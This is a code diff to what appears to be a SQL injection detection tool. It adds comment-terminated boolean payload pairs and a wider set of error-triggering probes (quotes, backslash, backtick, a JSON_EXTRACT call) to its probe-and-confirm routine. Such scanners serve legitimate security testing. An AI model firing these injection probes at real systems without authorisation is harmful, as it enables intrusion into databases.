@@ -185,12 +185,21 @@ def confirm_union(response_text: str, payload: str,
 # --------------------------------------------------------------------------- #
 
 def boolean_payloads(original_value: str) -> List[Tuple[str, str]]:
-    """(true_payload, false_payload) pairs for numeric and string contexts."""
+    """(true_payload, false_payload) pairs for numeric and string contexts.
+
+    Each context has TWO variants: raw and ``-- -`` terminated. The terminator
+    matters when the sink appends extra SQL after the injection point (e.g.
+    ``WHERE id=<v> AND status='active'``) — without it, the trailing clause
+    turns the full query into a syntax error, losing the boolean differential.
+    """
     ov = original_value
     return [
         (f"{ov} AND 1=1", f"{ov} AND 1=2"),
+        (f"{ov} AND 1=1-- -", f"{ov} AND 1=2-- -"),
         (f"{ov}' AND '1'='1", f"{ov}' AND '1'='2"),
+        (f"{ov}' AND 1=1-- -", f"{ov}' AND 1=2-- -"),
         (f"{ov}') AND ('1'='1", f"{ov}') AND ('1'='2"),
+        (f"{ov}') AND 1=1-- -", f"{ov}') AND 1=2-- -"),
     ]
 
 
@@ -270,7 +279,23 @@ def probe_and_confirm_sqli(
         baseline_text = inject(original_value)
 
     # 1) error-based -----------------------------------------------------------
-    for payload in (f"{original_value}'", f"{original_value}\"", f"{original_value}')"):
+    # Probe set covers the common DBMS syntax breakers from sql-injection.md:
+    # single/double quote, close-paren, backslash (MySQL escape of following
+    # quote), comma (invalid position inside LIMIT/IN), double-apostrophe
+    # (SQL-standard escape that still errors inside concat) and backtick
+    # (MySQL identifier quote). JSON_EXTRACT is a function-call error probe
+    # for APIs that filter raw quotes but accept JSON syntax (MySQL 5.7+).
+    error_probes = (
+        f"{original_value}'",
+        f"{original_value}\"",
+        f"{original_value}')",
+        f"{original_value}\\",
+        f"{original_value},",
+        f"{original_value}''",
+        f"{original_value}`",
+        f"{original_value} AND JSON_EXTRACT('{{\"a\":1}}','$.a')=1",
+    )
+    for payload in error_probes:
         resp = inject(payload)
         if not resp:
             continue
